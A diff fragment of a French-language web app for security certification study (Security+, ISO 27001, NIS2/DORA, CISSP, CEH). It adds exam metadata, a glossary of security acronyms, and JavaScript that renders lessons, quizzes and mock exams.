+f:[`Version V8 (SY0-801) lancée le 17 novembre 2026 ; la V7 (SY0-701) reste proposée pendant la période de transition fixée par CompTIA.`,`90 questions maximum, QCM et questions pratiques (PBQ), 90 minutes.`,`Score minimal : 750 sur une échelle de 100 à 900.`,`Aucun prérequis formel ; valable 3 ans avec formation continue.`],
+d:[{n:`Concepts généraux de sécurité`,w:16,t:[`fondamentaux`,`crypto`]},{n:`Menaces, vulnérabilités et attaques`,w:24,t:[`attaques`,`systemes`,`owasp`]},{n:`Architecture de sécurité`,w:19,t:[`reseaux`,`cloud`,`risques`]},{n:`Opérations de sécurité`,w:27,t:[`soc`,`identites`,`systemes`]},{n:`Gestion du programme et supervision`,w:14,t:[`gouvernance`,`risques`]}],
+r:[`fondamentaux`,`crypto`,`identites`,`reseaux`,`attaques`,`systemes`,`owasp`,`cloud`,`soc`,`risques`,`gouvernance`],lv:[0,1],q:40},
+{id:`iso-f`,n:`ISO 27001 Foundation`,c:`#a8551b`,s:`Comprendre la norme, le vocabulaire du SMSI et les mesures de l'annexe A.`,
+f:[`Délivrée par des organismes comme PECB, AFNOR ou d'autres organismes de formation accrédités.`,`Format variable selon l'organisme : en général un QCM d'environ une heure.`,`Objectif : connaître les clauses 4 à 10, l'annexe A, le cycle PDCA et le vocabulaire.`],
+d:[{n:`Gouvernance et vocabulaire`,w:25,t:[`gouvernance`]},{n:`Exigences du SMSI et annexe A`,w:50,t:[`iso27001`]},{n:`Gestion des risques`,w:25,t:[`risques`]}],
+r:[`gouvernance`,`iso27001`,`risques`,`fondamentaux`],lv:[0,1],q:30},
+{id:`iso-li`,n:`ISO 27001 Lead Implementer`,c:`#6d8a96`,s:`Mener un projet de SMSI de bout en bout, jusqu'à la certification.`,
+f:[`Proposée notamment par PECB et des organismes de formation accrédités ; le format d'examen dépend de l'organisme (souvent plusieurs heures, avec des études de cas).`,`Objectif : savoir initier, planifier, mettre en œuvre, surveiller et améliorer un SMSI.`,`Une expérience professionnelle en sécurité est demandée pour obtenir le titre complet.`],
+d:[{n:`Fondamentaux et lancement du projet`,w:20,t:[`gouvernance`,`iso27001`]},{n:`Planification et risques`,w:30,t:[`iso27001`,`risques`]},{n:`Mise en œuvre des mesures`,w:30,t:[`identites`,`systemes`,`soc`,`fondamentaux`]},{n:`Surveillance, audit, amélioration`,w:20,t:[`iso27001`,`nis2dora`]}],
+r:[`gouvernance`,`iso27001`,`risques`,`nis2dora`,`fondamentaux`,`identites`,`systemes`,`soc`],lv:[0,1,2],q:40},
+{id:`nis2dora`,n:`NIS2 et DORA`,c:`#2b8fb3`,s:`Préparer les certifications de type Lead Implementer NIS 2 ou DORA et piloter la mise en conformité.`,
+f:[`Plusieurs organismes (dont PECB) proposent des certifications NIS 2 et DORA, de niveau Foundation à Lead.`,`Objectif : qualifier une entité, mener l'analyse d'écarts, mettre en place gouvernance, gestion des risques, notification des incidents et gestion des tiers.`],
+d:[{n:`Textes et gouvernance`,w:35,t:[`nis2dora`,`gouvernance`]},{n:`Gestion des risques et SMSI`,w:30,t:[`iso27001`,`risques`]},{n:`Incidents, continuité et tiers`,w:35,t:[`soc`,`cloud`,`risques`]}],
+r:[`gouvernance`,`nis2dora`,`iso27001`,`risques`,`soc`,`cloud`],lv:[0,1,2],q:30},
+{id:`cissp`,n:`CISSP`,c:`#d9a400`,s:`La certification des responsables sécurité : 8 domaines, vision managériale et technique.`,
+f:[`Examen adaptatif (CAT) de 100 à 150 questions en 3 heures, score minimal 700 sur 1000.`,`Cinq ans d'expérience dans au moins deux des huit domaines sont exigés.`,`Le plan d'examen actuel s'applique jusqu'au 14 avril 2027 ; une mise à jour, toujours en huit domaines, entre en vigueur le 15 avril 2027.`],
+d:[{n:`1. Sécurité et gestion des risques`,w:16,t:[`gouvernance`,`risques`,`iso27001`]},{n:`2. Sécurité des actifs`,w:10,t:[`gouvernance`,`crypto`]},{n:`3. Architecture et ingénierie de sécurité`,w:13,t:[`fondamentaux`,`crypto`,`cloud`]},{n:`4. Sécurité des réseaux et communications`,w:13,t:[`reseaux`]},{n:`5. Gestion des identités et des accès`,w:13,t:[`identites`]},{n:`6. Évaluation et tests de sécurité`,w:12,t:[`systemes`,`pentest`]},{n:`7. Opérations de sécurité`,w:13,t:[`soc`,`risques`]},{n:`8. Sécurité du développement logiciel`,w:10,t:[`owasp`]}],
+r:[`gouvernance`,`risques`,`iso27001`,`fondamentaux`,`crypto`,`cloud`,`reseaux`,`identites`,`systemes`,`pentest`,`soc`,`owasp`],lv:[0,1,2],q:50},
+{id:`ceh`,n:`CEH v13`,c:`#7d8f3a`,s:`Le hacking éthique selon EC-Council : connaître les techniques d'attaque pour mieux défendre.`,
+f:[`Examen de connaissances : 125 QCM en 4 heures ; seuil de réussite variable selon la forme d'examen.`,`20 modules, de la reconnaissance à la cryptographie ; un examen pratique optionnel (CEH Practical) existe.`,`Prérequis : formation officielle ou deux ans d'expérience en sécurité.`],
+d:[{n:`Introduction, reconnaissance, scan, énumération (modules 1 à 4)`,w:20,t:[`pentest`,`reseaux`]},{n:`Vulnérabilités, systèmes, malwares (5 à 7)`,w:20,t:[`systemes`,`attaques`]},{n:`Sniffing, ingénierie sociale, DoS, sessions, évasion (8 à 12)`,w:20,t:[`attaques`,`pentest`,`reseaux`]},{n:`Web, SQLi, Wi-Fi, mobile (13 à 17)`,w:20,t:[`owasp`,`reseaux`]},{n:`IoT/OT, cloud, cryptographie (18 à 20)`,w:20,t:[`cloud`,`crypto`]}],
+r:[`fondamentaux`,`pentest`,`reseaux`,`attaques`,`systemes`,`owasp`,`identites`,`crypto`,`cloud`,`soc`],lv:[0,1,2],q:40}
+];
+window.PC.G=[
+[`3-2-1`,`Règle de sauvegarde : 3 copies, 2 supports, 1 hors ligne ou hors site.`],
+[`AAA`,`Authentication, Authorization, Accounting : authentifier, autoriser, tracer.`],
+[`ABAC`,`Contrôle d'accès fondé sur des attributs (utilisateur, ressource, contexte).`],
+[`ACL`,`Liste de contrôle d'accès.`],
+[`AES`,`Algorithme de chiffrement symétrique standard (128, 192, 256 bits).`],
+[`AIPD`,`Analyse d'impact relative à la protection des données (RGPD, art. 35). En anglais DPIA.`],
+[`ALE`,`Perte annuelle attendue : SLE × ARO.`],
+[`ANSSI`,`Agence nationale de la sécurité des systèmes d'information, autorité française.`],
+[`APT`,`Menace persistante avancée, souvent liée à un État.`],
+[`ARO`,`Fréquence annuelle d'occurrence d'un risque.`],
+[`ASVS`,`OWASP Application Security Verification Standard : exigences vérifiables en trois niveaux.`],
+[`ATT&CK`,`Base de connaissances MITRE des tactiques et techniques d'attaque.`],
+[`BCP / PCA`,`Plan de continuité d'activité.`],
+[`BEC`,`Compromission de messagerie professionnelle, fraude au virement.`],
+[`BIA`,`Analyse d'impact sur l'activité : processus critiques, RTO, RPO.`],
+[`BOLA`,`Autorisation défaillante au niveau objet (API1 de l'OWASP API Top 10).`],
+[`BYOD`,`Utilisation d'appareils personnels pour le travail.`],
+[`CA / AC`,`Autorité de certification, qui signe les certificats.`],
+[`CAB`,`Comité consultatif des changements.`],
+[`CASB`,`Courtier de sécurité d'accès au cloud.`],
+[`CER`,`Taux d'égale erreur d'un système biométrique.`],
+[`CERT-FR`,`Centre gouvernemental de veille, d'alerte et de réponse aux attaques informatiques.`],
+[`CIA`,`Confidentiality, Integrity, Availability (DIC en français).`],
+[`CIS Controls`,`18 contrôles de sécurité priorisés du Center for Internet Security.`],
+[`CNIL`,`Autorité française de protection des données.`],
+[`COPE`,`Appareil d'entreprise avec usage personnel autorisé.`],
+[`CRA`,`Cyber Resilience Act, règlement européen sur la sécurité des produits numériques.`],
+[`CRL`,`Liste de révocation de certificats.`],
+[`CSIRT`,`Équipe de réponse aux incidents de sécurité.`],
+[`CSPM`,`Gestion de la posture de sécurité du cloud.`],
+[`CSR`,`Demande de signature de certificat.`],
+[`CTI`,`Renseignement sur les menaces.`],
+[`CVE`,`Identifiant public d'une vulnérabilité.`],
+[`CVSS`,`Score de sévérité d'une vulnérabilité, de 0 à 10.`],
+[`CWE`,`Catalogue des types de faiblesses logicielles.`],
+[`DAC`,`Contrôle d'accès discrétionnaire : le propriétaire décide.`],
+[`DAST`,`Test dynamique d'une application en fonctionnement.`],
+[`DdA / SoA`,`Déclaration d'applicabilité (ISO 27001).`],
+[`DDoS`,`Déni de service distribué.`],
+[`DKIM`,`Signature des e-mails par le domaine émetteur.`],
+[`DLP`,`Prévention des fuites de données.`],
+[`DMARC`,`Politique appliquée aux e-mails qui échouent SPF ou DKIM, avec rapports.`],
+[`DMZ`,`Zone démilitarisée hébergeant les services exposés.`],
+[`DNSSEC`,`Extensions qui authentifient les réponses DNS.`],
+[`DORA`,`Règlement européen sur la résilience opérationnelle numérique du secteur financier.`],
+[`DPO`,`Délégué à la protection des données.`],
+[`EBIOS RM`,`Méthode d'appréciation des risques de l'ANSSI, en 5 ateliers.`],
+[`EDR`,`Détection et réponse sur les terminaux.`],
+[`EF`,`Facteur d'exposition : part de la valeur perdue lors d'un incident.`],
+[`EPSS`,`Probabilité d'exploitation d'une vulnérabilité.`],
+[`FAR / FRR`,`Taux de fausses acceptations / de faux rejets en biométrie.`],
+[`FIDO2`,`Standard d'authentification par clé, résistant au phishing (passkeys).`],
+[`FIM`,`Surveillance de l'intégrité des fichiers.`],
+[`HMAC`,`Code d'authentification de message fondé sur un hachage et une clé.`],
+[`HSM`,`Boîtier matériel de protection des clés cryptographiques.`],
+[`HSTS`,`En-tête imposant HTTPS au navigateur.`],
+[`IaaS / PaaS / SaaS`,`Infrastructure, plateforme ou logiciel en tant que service.`],
+[`IaC`,`Infrastructure décrite et déployée par du code.`],
+[`IDOR`,`Référence directe non sécurisée à un objet.`],
+[`IDS / IPS`,`Système de détection / de prévention d'intrusion.`],
+[`IoC / IoA`,`Indicateur de compromission / d'attaque.`],
+[`ISMS / SMSI`,`Système de management de la sécurité de l'information.`],
+[`KEV`,`Catalogue de la CISA des vulnérabilités activement exploitées.`],
+[`KRI / KPI`,`Indicateur clé de risque / de performance.`],
+[`LAPS`,`Gestion des mots de passe administrateur locaux Windows.`],
+[`MAC`,`Contrôle d'accès obligatoire par étiquettes. Aussi : adresse matérielle réseau.`],
+[`MDM`,`Gestion des appareils mobiles.`],
+[`MFA`,`Authentification multifacteur.`],
+[`MITM / on-path`,`Attaque de l'homme du milieu.`],
+[`MTBF / MTTR`,`Temps moyen entre pannes / de réparation.`],
+[`MTD / DMIA`,`Durée maximale d'interruption admissible.`],
+[`MTTD`,`Temps moyen de détection.`],
+[`NAC`,`Contrôle d'accès au réseau.`],
+[`NDR`,`Détection et réponse réseau.`],
+[`NGFW`,`Pare-feu nouvelle génération.`],
+[`NIS2`,`Directive européenne sur la cybersécurité des entités essentielles et importantes.`],
+[`OCSP`,`Vérification en ligne du statut d'un certificat.`],
+[`OIDC`,`OpenID Connect : authentification au-dessus d'OAuth 2.0.`],
+[`OSINT`,`Renseignement en sources ouvertes.`],
+[`OWASP`,`Fondation ouverte dédiée à la sécurité des applications.`],
+[`PAM`,`Gestion des accès à privilèges.`],
+[`PASSI`,`Prestataire d'audit de la sécurité des SI qualifié par l'ANSSI.`],
+[`PBQ`,`Question pratique de l'examen Security+.`],
+[`PDCA`,`Plan, Do, Check, Act : cycle d'amélioration continue.`],
+[`PFS`,`Confidentialité persistante : une clé volée ne déchiffre pas les sessions passées.`],
+[`PKI`,`Infrastructure à clés publiques.`],
+[`PRA / DRP`,`Plan de reprise d'activité.`],
+[`PSSI`,`Politique de sécurité des systèmes d'information.`],
+[`RADIUS`,`Protocole AAA pour l'accès réseau (Wi-Fi, VPN).`],
+[`RBAC`,`Contrôle d'accès par rôles.`],
+[`RGPD`,`Règlement général sur la protection des données.`],
+[`RoE`,`Règles d'engagement d'un test d'intrusion.`],
+[`RPO`,`Perte de données maximale admissible.`],
+[`RSSI / CISO`,`Responsable de la sécurité des systèmes d'information.`],
+[`RTO`,`Délai maximal de rétablissement d'un service.`],
+[`SAML`,`Standard XML de fédération d'identité.`],
+[`SAMM`,`Modèle de maturité OWASP du développement sécurisé.`],
+[`SASE`,`Réseau et sécurité fournis depuis le cloud.`],
+[`SAST`,`Analyse statique du code source.`],
+[`SBOM`,`Nomenclature des composants d'un logiciel.`],
+[`SCA`,`Analyse des composants et dépendances.`],
+[`SecNumCloud`,`Qualification ANSSI des offres cloud de confiance.`],
+[`SIEM`,`Collecte, corrélation et alerte sur les journaux.`],
+[`SLA`,`Accord de niveau de service.`],
+[`SLE`,`Perte unitaire : valeur de l'actif × facteur d'exposition.`],
+[`SOAR`,`Orchestration et automatisation de la réponse.`],
+[`SOC`,`Centre opérationnel de sécurité.`],
+[`SPF`,`Liste des serveurs autorisés à envoyer les e-mails d'un domaine.`],
+[`SSO`,`Authentification unique.`],
+[`SSRF`,`Falsification de requête côté serveur.`],
+[`STIX / TAXII`,`Format / protocole d'échange de renseignements sur les menaces.`],
+[`STRIDE`,`Modèle de menaces : usurpation, altération, répudiation, divulgation, déni de service, élévation de privilèges.`],
+[`TACACS+`,`Protocole AAA pour l'administration des équipements, chiffre tout le paquet.`],
+[`TLP`,`Traffic Light Protocol : règles de diffusion d'une information.`],
+[`TLPT`,`Test d'intrusion fondé sur la menace (DORA, TIBER-EU).`],
+[`TLS`,`Protocole de chiffrement des communications (version 1.3 recommandée).`],
+[`TOCTOU`,`Condition de course entre vérification et utilisation.`],
+[`TOTP / HOTP`,`Code à usage unique fondé sur le temps / sur un compteur.`],
+[`TPM`,`Puce de sécurité de la machine (clés, démarrage mesuré).`],
+[`VPN`,`Réseau privé virtuel chiffré.`],
+[`WAF`,`Pare-feu applicatif web.`],
+[`WPA3`,`Norme de sécurité Wi-Fi actuelle (SAE).`],
+[`WSTG`,`Guide OWASP de test de sécurité web.`],
+[`XDR`,`Détection et réponse étendues à plusieurs sources.`],
+[`XSS`,`Injection de script exécuté dans le navigateur d'une victime.`],
+[`Zero Trust`,`Aucune confiance implicite : chaque accès est vérifié.`]
+];
+
+</script>
+<script>
+{
+const PC=window.PC||{T:[],C:[],G:[]};
+const T=PC.T,C=PC.C||[],G=(PC.G||[]).slice().sort((a,b)=>a[0].localeCompare(b[0],`fr`));
+const LV=[`Débutant`,`Intermédiaire`,`Avancé`];
+const OFFICIAL={secplus:1,cissp:1};
+const byId=Object.fromEntries(T.map(t=>[t.id,t]));
+const $=s=>document.querySelector(s);
+const app=$(`#app`);
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const strip=s=>s.replace(/<[^>]+>/g,` `).replace(/&[a-z]+;/g,` `);
+
+let S={read:{},quiz:{},exam:{},cert:`secplus`};
+try{const r=JSON.parse(localStorage.getItem(`pc-progress-v2`)||`null`);if(r&&r.read)S=Object.assign(S,r)}catch(e){}
+const save=()=>{try{localStorage.setItem(`pc-progress-v2`,JSON.stringify(S))}catch(e){}};
+
+const lid=(t,i)=>`${t.id}-l${i+1}`;
+const done=t=>t.L.filter((_,i)=>S.read[lid(t,i)]).length;
+const pct=t=>Math.round(done(t)/t.L.length*100);
+const total=T.reduce((a,t)=>a+t.L.length,0);
+const mins=x=>Math.max(1,Math.round(strip(x.b).split(/\s+/).length/190));
+const certOf=id=>C.find(c=>c.id===id)||C[0];
+const certsFor=t=>C.filter(c=>c.r.includes(t.id));
+const nextIn=ids=>{for(const id of ids){const t=byId[id];if(!t)continue;const i=t.L.findIndex((_,k)=>!S.read[lid(t,k)]);if(i>=0)return[t,i]}return null};
+const shuffle=a=>{for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]]}return a};
+
+function chrome(cur){
+  $(`#menu`).innerHTML=T.map(t=>`<a href="#${t.id}" ${cur===t.id?`aria-current="page"`:``}><span class="ring" style="--p:${pct(t)}"></span>${esc(t.n)}</a>`).join(``);
+  document.querySelectorAll(`.tl a`).forEach(a=>{if(a.dataset.k===cur)a.setAttribute(`aria-current`,`page`);else a.removeAttribute(`aria-current`)});
+  const n=Object.keys(S.read).length;$(`#pill`).textContent=`${Math.round(n/total*100)} % lu`;
+  const m=$(`#menu a[aria-current]`);if(m)m.scrollIntoView({block:`nearest`,inline:`center`});
+}
+
+/* ---------- accueil ---------- */
+function home(){
+  const c=certOf(S.cert),nx=nextIn(c.r),best=S.exam[c.id];
+  const tw=c.d.reduce((a,d)=>a+d.w,0);
+  app.innerHTML=`<section class="band hero"><div class="in">
+    <h1>Votre carte vers la certification</h1>
+    <p class="lead">Choisissez votre objectif, puis suivez l'itinéraire : chaque étape est un thème, chaque thème se lit leçon par leçon, avec exercices, quiz et examen blanc. ${T.length} thèmes, ${total} leçons, du niveau débutant à avancé.</p>
+    <div class="chips" role="group" aria-label="Certification visée">${C.map(x=>`<button class="chip" data-cert="${x.id}" aria-pressed="${x.id===c.id}" style="--c:${x.c}"><i></i>${esc(x.n)}</button>`).join(``)}</div>
+    <div class="route" style="--c:${c.c}">
+      <h2>Itinéraire ${esc(c.n)}</h2><p class="sub">${esc(c.s)}</p>
+      <div class="line">${c.r.map(id=>{const t=byId[id];return t?`<a class="st ${nx&&nx[0]===t?`next`:``}" href="#${t.id}" style="--p:${pct(t)}"><span class="dot" style="display:block"></span><b>${esc(t.n)}</b><small>${done(t)} / ${t.L.length} leçons</small></a>`:``}).join(``)}</div>
+    </div>
+    <div class="cert">
+      <div><h2 style="font-size:22px;margin-bottom:8px">L'examen en bref</h2><ul class="facts">${c.f.map(f=>`<li>${esc(f)}</li>`).join(``)}</ul>
+      <div class="row" style="margin-top:18px">${nx?`<a class="btn mag" href="#${lid(nx[0],nx[1])}">${S.read[lid(byId[c.r[0]],0)]?`Continuer`:`Commencer`} : ${esc(nx[0].L[nx[1]].t)}</a>`:`<span class="btn alt" style="cursor:default">Itinéraire terminé</span>`}<a class="btn" href="#examen-${c.id}">Examen blanc (${c.q} questions)</a></div>
+      ${best!=null?`<p class="note">Meilleur score à l'examen blanc : ${best} %</p>`:``}</div>
+      <div style="--c:${c.c}"><h2 style="font-size:22px;margin-bottom:10px">${OFFICIAL[c.id]?`Domaines et poids officiels`:`Domaines couverts`}</h2><div class="dom">${c.d.map(d=>`<div><span>${esc(d.n)}</span><em>${OFFICIAL[c.id]?d.w+` %`:``}</em><span class="b"><i style="width:${Math.round(d.w/tw*100)}%"></i></span></div>`).join(``)}</div>
+      <p class="note">${OFFICIAL[c.id]?`Source : plan d'examen publié par l'organisme. L'examen blanc respecte ces proportions.`:`Pas de pondération officielle publiée : l'examen blanc utilise une répartition indicative.`}</p></div>
+    </div></div></section>
+  <section class="band"><div class="in"><h2 style="font-size:30px">Tous les thèmes</h2><p class="lead" style="margin-top:6px">Le menu suit l'ordre conseillé, en commençant par la gouvernance.</p>
+  <div class="grid">${T.map(t=>`<a class="card" href="#${t.id}"><h3>${esc(t.n)}</h3><p>${esc(t.s)}</p><span class="meter"><i style="width:${pct(t)}%"></i></span><small class="note">${done(t)} / ${t.L.length} leçons${S.quiz[t.id]!=null?` · quiz ${S.quiz[t.id]} %`:``}</small></a>`).join(``)}</div></div></section>`;
+  const ln=app.querySelector(`.st.next`);if(ln)ln.parentElement.scrollLeft=Math.max(0,ln.offsetLeft-30);
+}
+
+/* ---------- thème ---------- */
+let lvl=-1;
+function theme(t){
+  const ls=t.L.map((x,i)=>[x,i]).filter(([x])=>lvl<0||x.l===lvl);
+  const nx=nextIn([t.id]);
+  app.innerHTML=`<section class="band th"><div class="in">
+    <p class="crumb"><a href="#accueil">Carte</a> › ${esc(t.n)}</p>
+    <h1>${esc(t.n)}</h1><p class="lead">${esc(t.s)}</p>
+    <div class="tags">${certsFor(t).map(c=>`<span class="tag" style="--c:${c.c}">${esc(c.n)}</span>`).join(``)}</div>
+    <div class="row" style="margin-top:20px"><a class="btn mag" href="#${nx?lid(t,nx[1]):lid(t,0)}">${nx?(done(t)?`Reprendre`:`Commencer`):`Relire depuis le début`}</a><a class="btn alt" href="#${t.id}-quiz">Quiz du thème (${t.Q.length} questions)</a></div>
+    <p class="note" style="margin:12px 0 0">${done(t)} / ${t.L.length} leçons lues${S.quiz[t.id]!=null?` · meilleur score au quiz : ${S.quiz[t.id]} %`:``}</p>
+  </div></section>
+  <section class="band"><div class="in">
+    <div class="chips" role="group" aria-label="Filtrer par niveau" style="margin-top:0">${[-1,0,1,2].map(l=>`<button class="chip" data-l="${l}" aria-pressed="${lvl===l}">${l<0?`Tous les niveaux`:LV[l]}</button>`).join(``)}</div>
+    <ol class="les">${ls.map(([x,i])=>`<li><a href="#${lid(t,i)}"><span class="lv l${x.l}">${LV[x.l]}</span><strong>${esc(x.t)}</strong><small>${S.read[lid(t,i)]?`<span class="ok">Lu</span>`:`${mins(x)} min`}</small></a></li>`).join(``)||`<li class="note">Aucune leçon à ce niveau.</li>`}</ol>
+    <h2 class="sec">Exercices</h2><p class="note">Manipulez pour ancrer les notions.</p>
+    ${t.X.map((_,j)=>`<div class="ex" id="ex${j}"></div>`).join(``)}
+  </div></section>`;
+  t.X.forEach((x,j)=>EX[x.ty]&&EX[x.ty](app.querySelector(`#ex${j}`),x));
+}
+
+/* ---------- leçon ---------- */
+function lesson(t,i){
+  const x=t.L[i],id=lid(t,i),pv=i>0?lid(t,i-1):null,nx=i<t.L.length-1?lid(t,i+1):null;
+  app.innerHTML=`<div class="read">
+  <aside class="toc"><p>${esc(t.n)}</p>${t.L.map((y,k)=>`<a href="#${lid(t,k)}" ${k===i?`aria-current="true"`:``}><span class="d ${S.read[lid(t,k)]?`on`:``}"></span>${esc(y.t)}</a>`).join(``)}<a href="#${t.id}-quiz" style="margin-top:6px;font-weight:700">Quiz du thème</a></aside>
+  <article class="art">
+    <p class="crumb"><a href="#accueil">Carte</a> › <a href="#${t.id}">${esc(t.n)}</a> › Leçon ${i+1} sur ${t.L.length}</p>
+    <div class="row"><span class="lv l${x.l}">${LV[x.l]}</span><span class="note">${mins(x)} min de lecture</span></div>
+    <h1>${esc(x.t)}</h1>
+    <div class="prog"><i style="width:${Math.round((i+1)/t.L.length*100)}%"></i></div>
+    <div class="prose">${x.b}</div>
+    <div class="box"><strong>À retenir</strong>${x.k}</div>
+    ${x.x?`<div class="box ex"><strong>Pour l'examen</strong>${x.x}</div>`:``}
+    <div class="pager">
+      ${pv?`<a class="btn alt" href="#${pv}">Précédente</a>`:`<a class="btn alt" href="#${t.id}">Retour au thème</a>`}
+      <button class="btn mag" id="done">${S.read[id]?(nx?`Leçon suivante`:`Passer au quiz`):(nx?`J'ai compris, leçon suivante`:`J'ai compris, passer au quiz`)}</button>
+    </div>
+    <p class="note" style="margin-top:12px">Astuce : flèches gauche et droite du clavier pour naviguer.</p>
+  </article></div>`;
+  app.querySelector(`#done`).addEventListener(`click`,()=>{S.read[id]=1;save();location.hash=nx||`${t.id}-quiz`});
+  kb=e=>{if(e.target.closest(`input,textarea,select`))return;if(e.key===`ArrowRight`&&nx)location.hash=nx;if(e.key===`ArrowLeft`&&pv)location.hash=pv};
+}
+
+/* ---------- quiz et examen ---------- */
+let Z=null;
+function mkQ(q,t,dom){const ord=shuffle(q.o.map((_,k)=>k));return{q:q.q,o:ord.map(k=>q.o[k]),a:ord.indexOf(q.a),e:q.e,t,dom}}
+function startTheme(t){Z={kind:`theme`,id:t.id,title:`Quiz : ${t.n}`,back:`#${t.id}`,qs:shuffle(t.Q.map(q=>mkQ(q,t))),i:0,ans:[]}}
+function startExam(c){
+  const used=new Set(),qs=[],tw=c.d.reduce((a,d)=>a+d.w,0);
+  const pool=ids=>ids.flatMap(id=>(byId[id]?byId[id].Q.map((q,k)=>[q,byId[id],id+k]):[])).filter(([q,,k])=>c.lv.includes(q.l)&&!used.has(k));
+  c.d.forEach((d,di)=>{const n=Math.round(c.q*d.w/tw);shuffle(pool(d.t)).slice(0,n).forEach(([q,t,k])=>{used.add(k);qs.push(mkQ(q,t,di))})});
+  if(qs.length<c.q)shuffle(pool(c.r)).slice(0,c.q-qs.length).forEach(([q,t,k])=>{used.add(k);const di=c.d.findIndex(d=>d.t.includes(t.id));qs.push(mkQ(q,t,di))});
+  Z={kind:`exam`,id:c.id,cert:c,title:`Examen blanc : ${c.n}`,back:`#accueil`,qs:shuffle(qs).slice(0,c.q),i:0,ans:[],t0:Date.now()};
+}
+function quiz(){
+  if(Z.i>=Z.qs.length)return results();
+  const q=Z.qs[Z.i],n=Z.qs.length,ans=Z.ans[Z.i];
+  app.innerHTML=`<div class="qwrap"><p class="crumb"><a href="${Z.back}">Retour</a></p>
+  <div class="qhead"><h1>${esc(Z.title)}</h1><span class="note">Question ${Z.i+1} sur ${n}</span></div>
+  <div class="prog"><i style="width:${Math.round(Z.i/n*100)}%"></i></div>
+  <div class="qcard"><span class="tag">${esc(q.t.n)}</span><p class="qq">${esc(q.q)}</p>
+  <div class="opts">${q.o.map((o,k)=>`<button class="opt ${ans!=null?(k===q.a?`good`:k===ans?`bad`:``):``}" data-k="${k}" ${ans!=null?`disabled`:``}><kbd>${`ABCDEF`[k]}</kbd><span>${esc(o)}</span></button>`).join(``)}</div>
+  ${ans!=null?`<div class="fb ${ans===q.a?`g`:`r`}"><strong>${ans===q.a?`Bonne réponse.`:`Pas tout à fait.`}</strong> ${esc(q.e)}</div><div class="row" style="margin-top:16px;justify-content:flex-end"><button class="btn mag" id="nxt">${Z.i+1<n?`Question suivante`:`Voir mes résultats`}</button></div>`:``}
+  </div><p class="note" style="margin-top:12px">Clavier : touches A à D (ou 1 à 4) pour répondre, Entrée pour continuer.</p></div>`;
+  app.querySelectorAll(`.opt`).forEach(b=>b.addEventListener(`click`,()=>answer(+b.dataset.k)));
+  const nb=app.querySelector(`#nxt`);if(nb){nb.addEventListener(`click`,next);nb.focus()}
+  kb=e=>{if(e.target.closest(`input`))return;const k=`abcdef`.indexOf(e.key.toLowerCase()),d=`123456`.indexOf(e.key),idx=k>=0?k:d;if(Z.ans[Z.i]==null&&idx>=0&&idx<q.o.length){e.preventDefault();answer(idx)}else if(Z.ans[Z.i]!=null&&e.key===`Enter`){e.preventDefault();next()}};
+}
+function answer(k){Z.ans[Z.i]=k;quiz()}
+function next(){Z.i++;quiz();window.scrollTo(0,0)}
+function results(){
+  const n=Z.qs.length,ok=Z.qs.filter((q,i)=>Z.ans[i]===q.a).length,p=Math.round(ok/n*100);
+  if(Z.kind===`theme`)S.quiz[Z.id]=Math.max(S.quiz[Z.id]||0,p);else S.exam[Z.id]=Math.max(S.exam[Z.id]||0,p);save();
+  const groups=Z.kind===`exam`?Z.cert.d.map((d,di)=>{const qs=Z.qs.map((q,i)=>[q,i]).filter(([q])=>q.dom===di);return[d.n,qs.filter(([q,i])=>Z.ans[i]===q.a).length,qs.length]}).filter(g=>g[2]):null;
+  const miss=Z.qs.map((q,i)=>[q,i]).filter(([q,i])=>Z.ans[i]!==q.a);
+  const mn=Z.t0?Math.round((Date.now()-Z.t0)/60000):null;
+  app.innerHTML=`<div class="qwrap"><p class="crumb"><a href="${Z.back}">Retour</a></p><h1 style="font-size:clamp(26px,3vw,34px)">${esc(Z.title)}</h1>
+  <div class="qcard"><div class="row" style="gap:24px"><span class="big" style="color:${p>=80?`var(--ok)`:p>=65?`var(--brown)`:`var(--bad)`}">${p} %</span><div><strong>${ok} bonnes réponses sur ${n}</strong><p class="note" style="margin:4px 0 0">${p>=80?`Très bon niveau : vous êtes prêt sur ces notions.`:p>=65?`Presque : revoyez les points ci-dessous.`:`À retravailler : relisez les leçons concernées.`}${mn!=null?` Temps : ${mn} min.`:``}</p><p class="note" style="margin:4px 0 0">Seuils indicatifs ; les examens officiels ont leur propre barème.</p></div></div>
+  ${groups?`<h2 style="font-size:20px;margin:22px 0 10px">Par domaine</h2><div class="dom" style="--c:${Z.cert.c}">${groups.map(([nm,a,b])=>`<div><span>${esc(nm)}</span><em>${a}/${b}</em><span class="b"><i style="width:${Math.round(a/b*100)}%"></i></span></div>`).join(``)}</div>`:``}
+  <div class="row" style="margin-top:22px"><button class="btn mag" id="again">Recommencer</button><a class="btn alt" href="${Z.back}">Terminer</a></div></div>
+  ${miss.length?`<h2 style="font-size:22px;margin-top:30px">À revoir (${miss.length})</h2><ul class="miss">${miss.map(([q,i])=>`<li><strong>${esc(q.q)}</strong><br>Votre réponse : ${Z.ans[i]!=null?esc(q.o[Z.ans[i]]):`aucune`} · Bonne réponse : <strong>${esc(q.o[q.a])}</strong><br><span class="note">${esc(q.e)} <a href="#${q.t.id}">Revoir le thème ${esc(q.t.n)}</a></span></li>`).join(``)}</ul>`:``}</div>`;
+  app.querySelector(`#again`).addEventListener(`click`,()=>{Z.kind===`theme`?startTheme(byId[Z.id]):startExam(Z.cert);quiz()});
+  kb=null;chrome(Z.kind===`theme`?Z.id:``);
+}
+
+/* ---------- glossaire et recherche ---------- */
+function glossary(f=``){
+  const q=f.trim().toLowerCase(),list=G.filter(([a,b])=>!q||(a+` `+b).toLowerCase().includes(q));
+  app.innerHTML=`<section class="band"><div class="in" style="max-width:900px"><h1 style="font-size:clamp(32px,4vw,46px)">Glossaire des sigles</h1><p class="lead">${G.length} sigles et notions qu'on croise dans les examens.</p>
+  <input type="text" id="gf" value="${esc(f)}" placeholder="Filtrer : RTO, SAML, XSS..." style="margin-top:18px" aria-label="Filtrer le glossaire">
+  <dl class="glo">${list.map(([a,b])=>`<div><dt>${esc(a)}</dt><dd>${esc(b)}</dd></div>`).join(``)||`<div><dd>Aucun terme.</dd></div>`}</dl></div></section>`;
+  const gf=app.querySelector(`#gf`);gf.addEventListener(`input`,()=>{const v=gf.value,p=gf.selectionStart;glossary(v);const n=app.querySelector(`#gf`);n.focus();n.setSelectionRange(p,p)});
+}
